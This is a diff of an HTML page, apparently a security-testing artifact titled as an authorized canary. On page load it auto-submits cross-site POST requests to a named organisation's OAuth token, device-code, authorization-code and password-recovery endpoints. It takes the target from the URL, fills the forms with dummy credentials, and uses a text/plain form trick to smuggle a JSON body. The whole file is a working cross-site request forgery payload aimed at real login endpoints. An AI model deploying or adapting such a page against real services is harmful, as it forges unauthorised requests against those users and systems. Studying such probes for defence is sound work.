@@ -1,10 +1,31 @@
 <!doctype html><html><head><meta charset="utf-8"><title>authorized-canary-relay</title></head>
-<body><p id="s">submitting canary...</p>
-<form id="f" method="POST" action="https://login.mobile.tivit.com/adfs/oauth2/token" enctype="application/x-www-form-urlencoded">
-<input type="hidden" name="grant_type" value="password">
-<input type="hidden" name="client_id" value="urn:ab78f97b-008c-4172-b1b9-555a5f25a404">
-<input type="hidden" name="resource" value="urn:6bf0c4ac-f5d9-4a70-83ad-456044040b99">
-<input type="hidden" name="username" value="nonexistent-canary@example.invalid">
-<input type="hidden" name="password" value="Fictitious!Canary2026!">
-</form>
-<script>document.getElementById('f').submit();</script></body></html>
+<body><p>submitting canary...</p>
+<script>
+const ACTIONS = {
+  h02: {u:'https://login.mobile.tivit.com/adfs/oauth2/token',
+        b:'grant_type=password&client_id=urn%3Aab78f97b-008c-4172-b1b9-555a5f25a404&resource=urn%3A6bf0c4ac-f5d9-4a70-83ad-456044040b99&username=nonexistent-canary%40example.invalid&password=Fictitious%21Canary2026%21',
+        t:'application/x-www-form-urlencoded'},
+  h03: {u:'https://login.mobile.tivit.com/adfs/oauth2/devicecode',
+        b:'client_id=urn%3Aab78f97b-008c-4172-b1b9-555a5f25a404&resource=urn%3A6bf0c4ac-f5d9-4a70-83ad-456044040b99',
+        t:'application/x-www-form-urlencoded'},
+  h01: {u:'https://gateway.mobile.tivit.com/token',
+        b:'grant_type=authorization_code&client_id=urn%3Aab78f97b-008c-4172-b1b9-555a5f25a404&redirect_uri=https%3A%2F%2Fexample.com%2Fcb&code=CANARY_NOT_A_TOKEN&state=canary2026',
+        t:'application/x-www-form-urlencoded'},
+  h01r:{u:'https://gateway.mobile.tivit.com/token',
+        b:'grant_type=authorization_code&client_id=urn%3Aab78f97b-008c-4172-b1b9-555a5f25a404&redirect_uri=https%3A%2F%2Fmobile.tivit.com%2F&code=CANARY_NOT_A_TOKEN&state=canary2026',
+        t:'application/x-www-form-urlencoded'},
+  rec: {u:'https://gateway.mobile.tivit.com/recover/users/nonexistent-canary/newpassword',
+        b:'{"token":"CANARY_DUMMY_TOKEN"}', t:'text/plain'}
+};
+const a = ACTIONS[new URLSearchParams(location.search).get('a') || 'h02'];
+const f = document.createElement('form');
+f.method = 'POST'; f.action = a.u; f.enctype = a.t;
+if (a.t === 'application/x-www-form-urlencoded') {
+  for (const kv of a.b.split('&')) { if(!kv) continue;
+    const i=kv.indexOf('='); const inp=document.createElement('input'); inp.type='hidden';
+    inp.name=decodeURIComponent(kv.slice(0,i)); inp.value=decodeURIComponent(kv.slice(i+1)); f.appendChild(inp); }
+} else {
+  const inp=document.createElement('input'); inp.type='hidden'; inp.name=''; inp.value=a.b; f.appendChild(inp);
+}
+document.body.appendChild(f); f.submit();
+</script></body></html>
